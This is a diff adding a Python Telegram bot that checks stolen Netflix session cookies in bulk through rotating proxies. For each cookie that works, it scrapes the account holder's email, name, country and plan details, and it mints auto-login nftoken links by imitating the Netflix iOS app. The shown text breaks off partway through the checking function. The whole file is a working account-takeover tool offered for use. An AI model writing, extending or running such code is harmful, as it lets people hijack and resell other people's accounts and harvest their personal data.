@@ -1,0 +1,1960 @@
+#!/usr/bin/env python3
+"""
+Netflix Cookie Checker Telegram Bot
+python-telegram-bot v13 + Python 3.7
+
+"""
+
+from __future__ import print_function
+
+import hashlib
+import json
+import re
+import os
+import io
+import time
+import threading
+import zipfile
+from datetime import datetime, timezone
+import urllib.parse
+from threading import Lock
+from urllib.parse import urlparse, unquote
+
+import requests
+import urllib3
+from urllib3.exceptions import InsecureRequestWarning
+urllib3.disable_warnings(InsecureRequestWarning)
+from bs4 import BeautifulSoup
+from http.client import RemoteDisconnected
+from requests.exceptions import ConnectionError, RequestException
+from telegram.ext import Updater, CommandHandler, MessageHandler, Filters
+from pymongo import MongoClient, ReturnDocument
+from pymongo.errors import PyMongoError
+
+# ─────────────────────────────────────────────────────────────
+# CONFIG
+# ─────────────────────────────────────────────────────────────
+
+# --- exact constants from harshitkamboj/Netflix-NFToken-Generator ---
+NFT_API_URL = "https://ios.prod.ftl.netflix.com/iosui/user/15.48"
+NFT_QUERY_PARAMS = {
+    "appVersion": "15.48.1",
+    "config": '{"gamesInTrailersEnabled":"false","isTrailersEvidenceEnabled":"false","cdsMyListSortEnabled":"true","kidsBillboardEnabled":"true","addHorizontalBoxArtToVideoSummariesEnabled":"false","skOverlayTestEnabled":"false","homeFeedTestTVMovieListsEnabled":"false","baselineOnIpadEnabled":"true","trailersVideoIdLoggingFixEnabled":"true","postPlayPreviewsEnabled":"false","bypassContextualAssetsEnabled":"false","roarEnabled":"false","useSeason1AltLabelEnabled":"false","disableCDSSearchPaginationSectionKinds":["searchVideoCarousel"],"cdsSearchHorizontalPaginationEnabled":"true","searchPreQueryGamesEnabled":"true","kidsMyListEnabled":"true","billboardEnabled":"true","useCDSGalleryEnabled":"true","contentWarningEnabled":"true","videosInPopularGamesEnabled":"true","avifFormatEnabled":"false","sharksEnabled":"true"}',
+    "device_type": "NFAPPL-02-",
+    "esn": "NFAPPL-02-IPHONE8%3D1-PXA-02026U9VV5O8AUKEAEO8PUJETCGDD4PQRI9DEB3MDLEMD0EACM4CS78LMD334MN3MQ3NMJ8SU9O9MVGS6BJCURM1PH1MUTGDPF4S4200",
+    "idiom": "phone",
+    "iosVersion": "15.8.5",
+    "isTablet": "false",
+    "languages": "en-US",
+    "locale": "en-US",
+    "maxDeviceWidth": "375",
+    "model": "saget",
+    "modelType": "IPHONE8-1",
+    "odpAware": "true",
+    "path": '["account","token","default"]',
+    "pathFormat": "graph",
+    "pixelDensity": "2.0",
+    "progressive": "false",
+    "responseFormat": "json",
+}
+NFT_HEADERS = {
+    "User-Agent": "Argo/15.48.1 (iPhone; iOS 15.8.5; Scale/2.00)",
+    "x-netflix.request.attempt": "1",
+    "x-netflix.request.client.user.guid": "A4CS633D7VCBPE2GPK2HL4EKOE",
+    "x-netflix.context.profile-guid": "A4CS633D7VCBPE2GPK2HL4EKOE",
+    "x-netflix.request.routing": '{"path":"/nq/mobile/nqios/~15.48.0/user","control_tag":"iosui_argo"}',
+    "x-netflix.context.app-version": "15.48.1",
+    "x-netflix.argo.translated": "true",
+    "x-netflix.context.form-factor": "phone",
+    "x-netflix.context.sdk-version": "2012.4",
+    "x-netflix.client.appversion": "15.48.1",
+    "x-netflix.context.max-device-width": "375",
+    "x-netflix.context.ab-tests": "",
+    "x-netflix.tracing.cl.useractionid": "4DC655F2-9C3C-4343-8229-CA1B003C3053",
+    "x-netflix.client.type": "argo",
+    "x-netflix.client.ftl.esn": "NFAPPL-02-IPHONE8=1-PXA-02026U9VV5O8AUKEAEO8PUJETCGDD4PQRI9DEB3MDLEMD0EACM4CS78LMD334MN3MQ3NMJ8SU9O9MVGS6BJCURM1PH1MUTGDPF4S4200",
+    "x-netflix.context.locales": "en-US",
+    "x-netflix.context.top-level-uuid": "90AFE39F-ADF1-4D8A-B33E-528730990FE3",
+    "x-netflix.client.iosversion": "15.8.5",
+    "accept-language": "en-US;q=1",
+    "x-netflix.argo.abtests": "",
+    "x-netflix.context.os-version": "15.8.5",
+    "x-netflix.request.client.context": '{"appState":"foreground"}',
+    "x-netflix.context.ui-flavor": "argo",
+    "x-netflix.argo.nfnsm": "9",
+    "x-netflix.context.pixel-density": "2.0",
+    "x-netflix.request.toplevel.uuid": "90AFE39F-ADF1-4D8A-B33E-528730990FE3",
+    "x-netflix.request.client.timezoneid": "Asia/Dhaka",
+}
+
+def _load_dotenv(path=None):
+    """Load KEY=VALUE from .env next to this file. Does not overwrite existing env."""
+    if path is None:
+        path = os.path.join(os.path.dirname(os.path.abspath(__file__)), ".env")
+    if not os.path.isfile(path):
+        return False
+    try:
+        with open(path, "r", encoding="utf-8") as fh:
+            for raw in fh:
+                line = raw.strip()
+                if not line or line.startswith("#") or "=" not in line:
+                    continue
+                if line.lower().startswith("export "):
+                    line = line[7:].strip()
+                key, val = line.split("=", 1)
+                key = key.strip()
+                val = val.strip()
+                if len(val) >= 2 and ((val[0] == val[-1] == '"') or (val[0] == val[-1] == "'")):
+                    val = val[1:-1]
+                if key and key not in os.environ:
+                    os.environ[key] = val
+        return True
+    except Exception as exc:
+        print("[!] .env read failed: {}".format(exc))
+        return False
+
+
+_ENV_LOADED = _load_dotenv()
+
+BOT_TOKEN = os.environ.get("BOT_TOKEN", "").strip()
+ADMIN_IDS = [int(x) for x in os.environ.get("ADMIN_IDS", "").split(",") if x.strip()]
+MONGO_URI = os.environ.get("MONGO_URI", "").strip()
+MONGO_DB = os.environ.get("MONGO_DB", "netflix_bot").strip()
+USER_MODE = {}
+BULK_LOCK = threading.Lock()
+BULK_RUNNING = False
+BULK_CANCEL = threading.Event()
+BULK_QUEUE = []  # list of (bot, chat_id, bundles, user_id)
+_CREDITS_LOCK = threading.Lock()
+_MONGO_CLIENT = None
+_CREDITS_COL = None
+_USERS_COL = None
+_ACTIVITY_COL = None
+
+# bulk jobs per user: running flag only for messaging, not for blocking single
+MAX_RETRIES = 3
+REQUEST_TIMEOUT = 20
+
+PROXY_LIST = []
+PROXY_TYPE = "http"
+
+# ─────────────────────────────────────────────────────────────
+# GLOBALS
+# ─────────────────────────────────────────────────────────────
+LOCK = Lock()
+PROXY_INDEX = 0
+VALID_PROXIES = []
+SEEN_FINGERPRINTS = set()
+
+
+def unquote_cookie(value):
+    if not value:
+        return value
+    try:
+        return unquote(value)
+    except Exception:
+        return value
+
+
+def decode_hex_escapes(value):
+    if not value:
+        return value
+    value = re.sub(r"\\x([0-9A-Fa-f]{2})", lambda m: chr(int(m.group(1), 16)), value)
+    value = re.sub(r"\\u([0-9A-Fa-f]{4})", lambda m: chr(int(m.group(1), 16)), value)
+    return value
+
+
+def extract_info(response_text):
+    patterns = {
+        "localizedPlanName": (
+            r'"localizedPlanName"\s*:\s*\{\s*"fieldType"\s*:\s*"String"\s*,'
+            r'\s*"value"\s*:\s*"([^"]+)"'
+        ),
+        "emailAddress": r'"emailAddress"\s*:\s*"([^"]+)"',
+        "countryOfSignup": r'"countryOfSignup"\s*:\s*"([^"]+)"',
+        "memberSince": r'"memberSince"\s*:\s*"([^"]+)"',
+        "profileName": r'"profileName"\s*:\s*"([^"]+)"',
+        "firstName": r'"firstName"\s*:\s*"([^"]+)"',
+    }
+    result = {}
+    for key, pattern in patterns.items():
+        match = re.search(pattern, response_text)
+        result[key] = decode_hex_escapes(match.group(1)) if match else None
+    return result
+
+
+def cookie_fingerprint(cookies):
+    parts = []
+    for cookie in cookies:
+        if not isinstance(cookie, dict) or "name" not in cookie or "value" not in cookie:
+            continue
+        domain = str(cookie.get("domain", "")).lower()
+        path = str(cookie.get("path", ""))
+        name = str(cookie.get("name", ""))
+        value = str(cookie.get("value", ""))
+        parts.append("{}\t{}\t{}\t{}".format(domain, path, name, value))
+    if not parts:
+        return ""
+    payload = "\n".join(sorted(parts))
+    return hashlib.sha256(payload.encode("utf-8")).hexdigest()
+
+
+def is_netflix_account_url(url):
+    parsed = urlparse(url)
+    host = parsed.netloc.lower()
+    path = parsed.path.rstrip("/").lower()
+    return host.endswith("netflix.com") and path == "/account"
+
+
+def is_netflix_login_url(url):
+    parsed = urlparse(url)
+    host = parsed.netloc.lower()
+    path = parsed.path.rstrip("/").lower()
+    return host.endswith("netflix.com") and path.endswith("/login")
+
+
+def is_netflix_browse_url(url):
+    parsed = urlparse(url)
+    host = parsed.netloc.lower()
+    path = parsed.path.rstrip("/").lower()
+    return host.endswith("netflix.com") and path.startswith("/browse")
+
+
+def parse_proxy_line(line, proxy_type):
+    line = line.strip()
+    if not line or line.startswith("#"):
+        return None
+    if "@" in line:
+        return "{}://{}".format(proxy_type, line)
+    parts = line.split(":")
+    if len(parts) == 2:
+        return "{}://{}:{}".format(proxy_type, parts[0], parts[1])
+    if len(parts) == 4:
+        host, port, user, passwd = parts
+        return "{}://{}:{}@{}:{}".format(proxy_type, user, passwd, host, port)
+    return None
+
+
+def get_next_proxy():
+    global PROXY_INDEX
+    if not VALID_PROXIES:
+        return None
+    with LOCK:
+        proxy = VALID_PROXIES[PROXY_INDEX % len(VALID_PROXIES)]
+        PROXY_INDEX += 1
+    return proxy
+
+
+def load_cookies(data):
+    if isinstance(data, (bytes, bytearray)):
+        text = data.decode("utf-8", errors="ignore")
+    else:
+        text = str(data)
+    text = text.strip()
+
+    try:
+        cookies = json.loads(text)
+        if isinstance(cookies, list):
+            return cookies
+        if isinstance(cookies, dict) and "cookies" in cookies:
+            return cookies["cookies"]
+    except Exception:
+        pass
+
+    # Cookie-header / key=value form: NetflixId=...; SecureNetflixId=...
+    header_cookies = []
+    # also accept pure single-line NetflixId=...
+    flat = text.replace("\r", "\n")
+    # pull every Name=Value for known keys (value may contain = and %)
+    for name in ("NetflixId", "SecureNetflixId", "nfvdid"):
+        pattern = r"(?:^|[;\s\n])" + name + r"=([^;\n\r]+)"
+        m = re.search(pattern, flat)
+        if m:
+            header_cookies.append({
+                "domain": ".netflix.com",
+                "flag": "TRUE",
+                "path": "/",
+                "secure": True,
+                "expiration": "0",
+                "name": name,
+                "value": m.group(1).strip().strip('"').strip("'"),
+            })
+    if header_cookies and any(c["name"] == "NetflixId" for c in header_cookies):
+        return header_cookies
+
+    cookies = []
+    for line in flat.splitlines():
+        line = str(line).strip()
+        if not line or line.startswith("#"):
+            continue
+        if " |" in line:
+            line = line.split(" |")[0].strip()
+        # single-line name=value
+        if re.match(r"^(NetflixId|SecureNetflixId|nfvdid)=", line):
+            name, value = line.split("=", 1)
+            cookies.append({
+                "domain": ".netflix.com",
+                "flag": "TRUE",
+                "path": "/",
+                "secure": True,
+                "expiration": "0",
+                "name": name.strip(),
+                "value": value.strip().strip('"').strip("'"),
+            })
+            continue
+        if "\t" in line:
+            fields = line.split("\t")
+        else:
+            # netscape is 7 fields; value is the rest after name
+            parts = line.split()
+            if len(parts) >= 7:
+                fields = parts[:6] + [" ".join(parts[6:])]
+            else:
+                fields = parts
+        if len(fields) >= 7:
+            cookies.append({
+                "domain": fields[0].replace("www", ""),
+                "flag": fields[1],
+                "path": fields[2],
+                "secure": str(fields[3]).upper() == "TRUE",
+                "expiration": fields[4],
+                "name": fields[5],
+                "value": fields[6],
+            })
+    return cookies if cookies else None
+
+
+def cookie_header(cookies, decode):
+    wanted = {}
+    for cookie in cookies:
+        name = cookie.get("name")
+        value = cookie.get("value")
+        if name in ("NetflixId", "SecureNetflixId") and value:
+            wanted[name] = unquote_cookie(value) if decode else value
+    if "NetflixId" not in wanted:
+        return None
+    return "; ".join(
+        "{}={}".format(name, wanted[name])
+        for name in ("NetflixId", "SecureNetflixId")
+        if name in wanted
+    )
+
+
+def _token_from_payload(data):
+    if not isinstance(data, dict):
+        return None
+    node = (data.get("data") or {}).get("createAutoLoginToken")
+    if isinstance(node, str) and node and not node.startswith("v%3D") and not node.startswith("v=3"):
+        return node
+    if isinstance(node, dict):
+        for key in ("token", "value", "nftoken"):
+            val = node.get(key)
+            if isinstance(val, str) and val and not val.startswith("v%3D") and not val.startswith("v=3"):
+                return val
+    ios = (
+        (((data.get("value") or {}).get("account") or {}).get("token") or {}).get("default")
+        or {}
+    )
+    if isinstance(ios, dict):
+        val = ios.get("token")
+        if isinstance(val, str) and val and not val.startswith("v%3D") and not val.startswith("v=3"):
+            return val
+    return None
+
+
+IOS_API_URL = "https://ios.prod.ftl.netflix.com/iosui/user/15.48"
+IOS_QUERY_PARAMS = {
+    "appVersion": "15.48.1",
+    "config": (
+        '{"gamesInTrailersEnabled":"false","isTrailersEvidenceEnabled":"false",'
+        '"cdsMyListSortEnabled":"true","kidsBillboardEnabled":"true",'
+        '"addHorizontalBoxArtToVideoSummariesEnabled":"false","skOverlayTestEnabled":"false",'
+        '"homeFeedTestTVMovieListsEnabled":"false","baselineOnIpadEnabled":"true",'
+        '"trailersVideoIdLoggingFixEnabled":"true","postPlayPreviewsEnabled":"false",'
+        '"bypassContextualAssetsEnabled":"false","roarEnabled":"false",'
+        '"useSeason1AltLabelEnabled":"false",'
+        '"disableCDSSearchPaginationSectionKinds":["searchVideoCarousel"],'
+        '"cdsSearchHorizontalPaginationEnabled":"true","searchPreQueryGamesEnabled":"true",'
+        '"kidsMyListEnabled":"true","billboardEnabled":"true","useCDSGalleryEnabled":"true",'
+        '"contentWarningEnabled":"true","videosInPopularGamesEnabled":"true",'
+        '"avifFormatEnabled":"false","sharksEnabled":"true"}'
+    ),
+    "device_type": "NFAPPL-02-",
+    "esn": (
+        "NFAPPL-02-IPHONE8=1-PXA-02026U9VV5O8AUKEAEO8PUJETCGDD4PQRI9DEB3MDLEMD0EACM4CS78L"
+        "MD334MN3MQ3NMJ8SU9O9MVGS6BJCURM1PH1MUTGDPF4S4200"
+    ),
+    "idiom": "phone",
+    "iosVersion": "15.8.5",
+    "isTablet": "false",
+    "languages": "en-US",
+    "locale": "en-US",
+    "maxDeviceWidth": "375",
+    "model": "saget",
+    "modelType": "IPHONE8-1",
+    "odpAware": "true",
+    "path": '["account","token","default"]',
+    "pathFormat": "graph",
+    "pixelDensity": "2.0",
+    "progressive": "false",
+    "responseFormat": "json",
+}
+IOS_HEADERS = {
+    "User-Agent": "Argo/15.48.1 (iPhone; iOS 15.8.5; Scale/2.00)",
+    "x-netflix.request.attempt": "1",
+    "x-netflix.request.client.user.guid": "A4CS633D7VCBPE2GPK2HL4EKOE",
+    "x-netflix.context.profile-guid": "A4CS633D7VCBPE2GPK2HL4EKOE",
+    "x-netflix.request.routing": (
+        '{"path":"/nq/mobile/nqios/~15.48.0/user","control_tag":"iosui_argo"}'
+    ),
+    "x-netflix.context.app-version": "15.48.1",
+    "x-netflix.argo.translated": "true",
+    "x-netflix.context.form-factor": "phone",
+    "x-netflix.context.sdk-version": "2012.4",
+    "x-netflix.client.appversion": "15.48.1",
+    "x-netflix.context.max-device-width": "375",
+    "x-netflix.client.type": "argo",
+    "x-netflix.client.ftl.esn": (
+        "NFAPPL-02-IPHONE8=1-PXA-02026U9VV5O8AUKEAEO8PUJETCGDD4PQRI9DEB3MDLEMD0EACM4CS78L"
+        "MD334MN3MQ3NMJ8SU9O9MVGS6BJCURM1PH1MUTGDPF4S4200"
+    ),
+    "x-netflix.context.locales": "en-US",
+    "x-netflix.client.iosversion": "15.8.5",
+    "accept-language": "en-US;q=1",
+    "x-netflix.context.os-version": "15.8.5",
+    "x-netflix.request.client.context": '{"appState":"foreground"}',
+    "x-netflix.context.ui-flavor": "argo",
+    "x-netflix.context.pixel-density": "2.0",
+    "x-netflix.request.client.timezoneid": "Asia/Singapore",
+}
+
+
+
+def cookies_to_netscape(cookies):
+    lines = ["# Netscape HTTP Cookie File"]
+    for c in cookies or []:
+        name = str(c.get("name") or "")
+        value = str(c.get("value") or "")
+        if not name:
+            continue
+        domain = str(c.get("domain") or ".netflix.com")
+        if not domain.startswith("."):
+            domain = "." + domain.lstrip(".")
+        path_v = str(c.get("path") or "/")
+        secure = "TRUE" if c.get("secure") else "FALSE"
+        exp = str(c.get("expiration") or "0")
+        lines.append("\t".join([domain, "TRUE", path_v, secure, exp, name, value]))
+    return "\n".join(lines) + "\n"
+
+def mint_nftoken(cookies):
+    """Exact create_nftoken from harshitkamboj/Netflix-Cookie-Checker."""
+    netflix_id = None
+    for c in cookies or []:
+        if str(c.get("name") or "") == "NetflixId":
+            netflix_id = str(c.get("value") or "")
+            break
+    if not netflix_id:
+        raise ValueError("Missing required cookies for NFToken")
+
+    # try raw value and url-unquoted value (both appear in the wild)
+    id_variants = []
+    for candidate in (netflix_id, urllib.parse.unquote(netflix_id)):
+        if candidate and candidate not in id_variants:
+            id_variants.append(candidate)
+
+    last = "Token missing in response"
+    for nid in id_variants:
+        headers = dict(NFT_HEADERS)
+        headers["Cookie"] = "NetflixId=" + nid
+        try:
+            response = requests.get(
+                NFT_API_URL,
+                params=NFT_QUERY_PARAMS,
+                headers=headers,
+                timeout=REQUEST_TIMEOUT,
+                verify=False,
+            )
+            if response.status_code != 200:
+                last = "NFToken API status {}".format(response.status_code)
+                continue
+            data = response.json()
+            token_data = (
+                (((data.get("value") or {}).get("account") or {}).get("token") or {}).get("default")
+                or {}
+            )
+            token = token_data.get("token") if isinstance(token_data, dict) else None
+            if isinstance(token, str) and token.strip():
+                # strip accidental whitespace / escapes like harshit decode
+                token = token.strip().replace("\\/", "/")
+                return token
+            last = "Token missing in response"
+        except Exception as exc:
+            last = str(exc)
+            continue
+    raise ValueError(last)
+
+
+def verify_nftoken_login(token):
+    """Hit PC link once; return True if NetflixId cookie is set."""
+    if not token:
+        return False, "no token"
+    url = "https://netflix.com/?nftoken=" + token
+    try:
+        session = requests.Session()
+        response = session.get(
+            url,
+            headers={
+                "User-Agent": (
+                    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
+                    "AppleWebKit/537.36 (KHTML, like Gecko) "
+                    "Chrome/120.0.0.0 Safari/537.36"
+                ),
+                "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+            },
+            timeout=REQUEST_TIMEOUT,
+            verify=False,
+            allow_redirects=True,
+        )
+        has_nf = any(c.name == "NetflixId" for c in session.cookies)
+        final = response.url or ""
+        logged = has_nf and "/login" not in final.lower()
+        return logged, final[:80]
+    except Exception as exc:
+        return False, str(exc)
+
+
+
+
+def _first_str(text, patterns):
+    for pat in patterns:
+        m = re.search(pat, text, re.I)
+        if m:
+            return m.group(1).strip()
+    return None
+
+
+def _first_bool(text, patterns):
+    for pat in patterns:
+        m = re.search(pat, text, re.I)
+        if m:
+            val = m.group(1).strip().lower()
+            if val in ("true", "1", "yes"):
+                return True
+            if val in ("false", "0", "no"):
+                return False
+    return None
+
+
+def check_single_cookie(cookies):
+    fingerprint = cookie_fingerprint(cookies)
+    if fingerprint and fingerprint in SEEN_FINGERPRINTS:
+        return {"status": "duplicate", "message": "Duplicate cookie fingerprint"}
+
+    session = requests.Session()
+    session.trust_env = False
+    session.headers.update({
+        "Accept-Encoding": "identity",
+        "User-Agent": (
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
+            "AppleWebKit/537.36 (KHTML, like Gecko) "
+            "Chrome/120.0.0.0 Safari/537.36"
+        ),
+    })
+
+    for cookie in cookies:
+        try:
+            name = cookie.get("name")
+            value = cookie.get("value")
+            if name and value:
+                try:
+                    val = unquote_cookie(value)
+                    # requests cookie jar is latin-1; strip non-latin1 junk
+                    val = val.encode("latin-1", errors="ignore").decode("latin-1")
+                    name_s = str(name).encode("latin-1", errors="ignore").decode("latin-1")
+                    if name_s and val:
+                        session.cookies.set(name_s, val, domain=".netflix.com")
+                except Exception:
+                    pass
+        except Exception:
+            pass
+
+    proxy = get_next_proxy()
+    if proxy:
+        session.proxies.update({"http": proxy, "https": proxy})
+
+    for attempt in range(MAX_RETRIES):
+        try:
+            request_proxies = dict(session.proxies) if VALID_PROXIES else None
+
+            account_resp = session.get(
+                "https://www.netflix.com/YourAccount",
+                timeout=REQUEST_TIMEOUT,
+                allow_redirects=True,
+                proxies=request_proxies,
+            )
+            account_resp.raise_for_status()
+
+            if not is_netflix_account_url(account_resp.url):
+                reason = (
+                    "redirected to login"
+                    if is_netflix_login_url(account_resp.url)
+                    else "ended at {}".format(account_resp.url)
+                )
+                return {"status": "expired", "message": reason}
+
+            browse_resp = session.get(
+                "https://www.netflix.com/browse",
+                timeout=REQUEST_TIMEOUT,
+                allow_redirects=True,
+                proxies=request_proxies,
+            )
+            browse_resp.raise_for_status()
+            if not is_netflix_browse_url(browse_resp.url):
+                return {"status": "expired", "message": "browse redirected"}
+
+            text = account_resp.text
+            info = extract_info(text)
+
+            membership = "UNKNOWN"
+            status_match = re.search(
+                r'"(?:membershipStatus|currentMembershipStatus)"\s*:\s*"([A-Z_]+)"',
+                text,
+            )
+            if status_match:
+                membership = status_match.group(1)
+
+            plan = info.get("localizedPlanName") or "Unknown"
+            email = info.get("emailAddress") or "Unknown"
+            country = info.get("countryOfSignup") or "Unknown"
+            member_since = info.get("memberSince") or "Unknown"
+            name = info.get("profileName") or info.get("firstName") or "Unknown"
+
+            # search account + browse HTML together
+            page = text + "\n" + (browse_resp.text or "")
+
+            video_quality = _first_str(page, [
+                r'videoQuality"\s*:\s*\{\s*"fieldType"\s*:\s*"String"\s*,\s*"value"\s*:\s*"([^"]+)"',
+                r'"(?:videoQuality|maxVideoQuality)"\s*:\s*"([^"]+)"',
+                r'"quality"\s*:\s*"([^"]+)"',
+            ]) or "Unknown"
+            max_streams = _first_str(page, [
+                r'maxStreams"\s*:\s*\{\s*"fieldType"\s*:\s*"Numeric"\s*,\s*"value"\s*:\s*([^,}]+)',
+                r'"(?:maxStreams|streamLimit)"\s*:\s*"?(\d+)"?',
+            ]) or "?"
+
+            # profiles: count unique profileName / Profile typename names
+            profile_names = []
+            for pat in (
+                r'"profileName"\s*:\s*"([^"]+)"',
+                r'"profileName"\s*:\s*\{\s*"fieldType"\s*:\s*"String"\s*,\s*"value"\s*:\s*"([^"]+)"',
+            ):
+                for found in re.findall(pat, page):
+                    if found and found not in profile_names:
+                        profile_names.append(found)
+            for m in re.finditer(r'"__typename"\s*:\s*"Profile"', page):
+                snippet = page[m.start(): m.start() + 1200]
+                nm = re.search(r'"name"\s*:\s*"([^"]+)"', snippet)
+                if nm and nm.group(1) not in profile_names:
+                    profile_names.append(nm.group(1))
+            profiles = str(len(profile_names)) if profile_names else "?"
+
+            household_active = _first_bool(page, [
+                r'"isHouseholdActive"\s*:\s*(true|false)',
+                r'"householdActive"\s*:\s*(true|false)',
+                r'"isInHousehold"\s*:\s*(true|false)',
+                r'"household"\s*:\s*\{[^}]{0,200}"isActive"\s*:\s*(true|false)',
+            ])
+            playback_allowed = _first_bool(page, [
+                r'"playbackAllowed"\s*:\s*(true|false)',
+                r'"isPlaybackEnabled"\s*:\s*(true|false)',
+                r'"canPlay"\s*:\s*(true|false)',
+                r'"isStreamingEnabled"\s*:\s*(true|false)',
+            ])
+            has_service = _first_bool(page, [
+                r'"hasService"\s*:\s*(true|false)',
+                r'"isSubscriber"\s*:\s*(true|false)',
+                r'"hasActiveSubscription"\s*:\s*(true|false)',
+            ])
+            if has_service is None and membership == "CURRENT_MEMBER":
+                has_service = True
+            paused = _first_bool(page, [
+                r'"isPaused"\s*:\s*(true|false)',
+                r'"paused"\s*:\s*(true|false)',
+                r'"membershipPaused"\s*:\s*(true|false)',
+                r'"isMembershipPaused"\s*:\s*(true|false)',
+            ])
+            pending_pause = _first_bool(page, [
+                r'"pendingPause"\s*:\s*(true|false)',
+                r'"isPendingPause"\s*:\s*(true|false)',
+                r'"pausePending"\s*:\s*(true|false)',
+            ])
+            on_hold = _first_bool(page, [
+                r'"holdStatus"\s*:\s*(true|false)',
+                r'"isUserOnHold"\s*:\s*(true|false)',
+                r'"isOnHold"\s*:\s*(true|false)',
+                r'"pastDue"\s*:\s*(true|false)',
+                r'"isPastDue"\s*:\s*(true|false)',
+            ])
+            account_owner = _first_bool(page, [
+                r'"isAccountOwner"\s*:\s*(true|false)',
+                r'"accountOwner"\s*:\s*(true|false)',
+                r'"isPrimary"\s*:\s*(true|false)',
+                r'"isPrimaryProfile"\s*:\s*(true|false)',
+            ])
+            ads_plan = _first_bool(page, [
+                r'"isAdsPlan"\s*:\s*(true|false)',
+                r'"hasAds"\s*:\s*(true|false)',
+                r'"adsPlan"\s*:\s*(true|false)',
+                r'"withAds"\s*:\s*(true|false)',
+                r'"planHasAds"\s*:\s*(true|false)',
+            ])
+            free_trial = _first_bool(page, [
+                r'"isFreeTrial"\s*:\s*(true|false)',
+                r'"freeTrial"\s*:\s*(true|false)',
+                r'"inFreeTrial"\s*:\s*(true|false)',
+                r'"isTrial"\s*:\s*(true|false)',
+            ])
+            partner_billed = _first_bool(page, [
+                r'"isPartnerBilled"\s*:\s*(true|false)',
+                r'"partnerBilled"\s*:\s*(true|false)',
+                r'"isPartner"\s*:\s*(true|false)',
+            ])
+            password_status = _first_str(page, [
+                r'"passwordStatus"\s*:\s*"([^"]+)"',
+                r'"passwordState"\s*:\s*"([^"]+)"',
+                r'"credentialStatus"\s*:\s*"([^"]+)"',
+            ])
+            credits_remaining = _first_str(page, [
+                r'"creditsRemaining"\s*:\s*"?(\d+)"?',
+                r'"giftCreditBalance"\s*:\s*"?(\d+)"?',
+                r'"creditBalance"\s*:\s*"?(\d+)"?',
+            ])
+
+            # Extra members: section flag + slots
+            show_extra = _first_bool(page, [
+                r'"showExtraMemberSection"\s*:\s*\{\s*"fieldType"\s*:\s*"Boolean"\s*,\s*"value"\s*:\s*(true|false)',
+                r'"showExtraMemberSection"\s*:\s*(true|false)',
+            ])
+            if show_extra is None and "EXTRA_MEMBER" in page:
+                show_extra = True
+            extra_member_slots = _first_str(page, [
+                r'"availableExtraMemberSlots"\s*:\s*"?(\d+)"?',
+                r'"extraMemberSlots?"\s*:\s*"?(\d+)"?',
+                r'"maxExtraMembers"\s*:\s*"?(\d+)"?',
+                r'"extraMemberSlotCount"\s*:\s*"?(\d+)"?',
+                r'"remainingExtraMemberSlots"\s*:\s*"?(\d+)"?',
+                r'"extraMembersRemaining"\s*:\s*"?(\d+)"?',
+                r'"numberOfExtraMembers"\s*:\s*"?(\d+)"?',
+                r'"extraMemberCount"\s*:\s*"?(\d+)"?',
+            ])
+
+            extra_members = False
+            em_page = ""
+            try:
+                em_resp = session.get(
+                    "https://www.netflix.com/accountowner/addextramember",
+                    allow_redirects=True,
+                    timeout=REQUEST_TIMEOUT,
+                    proxies=request_proxies,
+                )
+                if em_resp.status_code in (200, 302) and not is_netflix_login_url(em_resp.url or ""):
+                    extra_members = True
+                    em_page = em_resp.text or ""
+            except Exception:
+                pass
+
+            if show_extra is True:
+                extra_members = True
+            if not extra_members and "EXTRA_MEMBER" in page:
+                extra_members = True
+
+            if extra_member_slots is None and em_page:
+                extra_member_slots = _first_str(em_page, [
+                    r'"availableExtraMemberSlots"\s*:\s*"?(\d+)"?',
+                    r'"extraMemberSlots?"\s*:\s*"?(\d+)"?',
+                    r'"maxExtraMembers"\s*:\s*"?(\d+)"?',
+                    r'"remainingExtraMemberSlots"\s*:\s*"?(\d+)"?',
+                    r'"slotsRemaining"\s*:\s*"?(\d+)"?',
+                    r'"slotCount"\s*:\s*"?(\d+)"?',
+                ])
+            # count existing extra members mentioned on page
+            if extra_member_slots is None:
+                used = _first_str(page + em_page, [
+                    r'"usedExtraMemberSlots"\s*:\s*"?(\d+)"?',
+                    r'"currentExtraMembers"\s*:\s*"?(\d+)"?',
+                    r'"activeExtraMembers"\s*:\s*"?(\d+)"?',
+                ])
+                max_em = _first_str(page + em_page, [
+                    r'"maxExtraMembers"\s*:\s*"?(\d+)"?',
+                    r'"extraMemberLimit"\s*:\s*"?(\d+)"?',
+                ])
+                if max_em is not None:
+                    try:
+                        if used is not None:
+                            extra_member_slots = str(max(0, int(max_em) - int(used)))
+                        else:
+                            extra_member_slots = max_em
+                    except Exception:
+                        extra_member_slots = max_em
+
+            # sensible defaults when Netflix omits keys but membership is clear
+            if membership == "CURRENT_MEMBER":
+                if playback_allowed is None and on_hold is not True:
+                    playback_allowed = True
+                if paused is None and on_hold is not True:
+                    paused = False
+                if pending_pause is None:
+                    pending_pause = False
+                if free_trial is None:
+                    free_trial = False
+                if household_active is None:
+                    # household restriction usually surfaces as on_hold / playback false
+                    household_active = True if on_hold is not True else False
+                if account_owner is None:
+                    account_owner = True
+            if on_hold is None:
+                on_hold = False
+            if extra_member_slots is None:
+                extra_member_slots = "1" if extra_members else "0"
+            if profiles == "?" and membership == "CURRENT_MEMBER":
+                profiles = "1"
+
+            pc_link = None
+            mobile_link = None
+            minted_token = None
+            tv_link = None
+            mint_error = None
+            try:
+                minted = mint_nftoken(cookies)
+                minted_token = minted
+                pc_link = "https://netflix.com/?nftoken=" + minted
+                mobile_link = "https://netflix.com/unsupported?nftoken=" + minted
+                tv_link = "https://netflix.com/tv2?nftoken=" + minted
+                ok_login, verify_info = verify_nftoken_login(minted)
+                if not ok_login:
+                    mint_error = "token minted but browser session not accepted ({})".format(verify_info)
+            except Exception as exc:
+                mint_error = str(exc)
+
+            if fingerprint:
+                SEEN_FINGERPRINTS.add(fingerprint)
+
+            return {
+                "status": "working",
+                "membership": membership,
+                "plan": plan,
+                "video_quality": video_quality,
+                "max_streams": max_streams,
+                "name": name,
+                "email": email,
+                "country": country,
+                "member_since": member_since,
+                "extra_members": extra_members,
+                "profiles": profiles,
+                "household_active": household_active,
+                "playback_allowed": playback_allowed,
+                "has_service": has_service,
+                "paused": paused,
+                "pending_pause": pending_pause,
+                "on_hold": on_hold,
+                "account_owner": account_owner,
+                "extra_member_slots": extra_member_slots,
+                "ads_plan": ads_plan,
+                "free_trial": free_trial,
+                "partner_billed": partner_billed,
+                "password_status": password_status,
+                "credits_remaining": credits_remaining,
+                "token": minted_token,
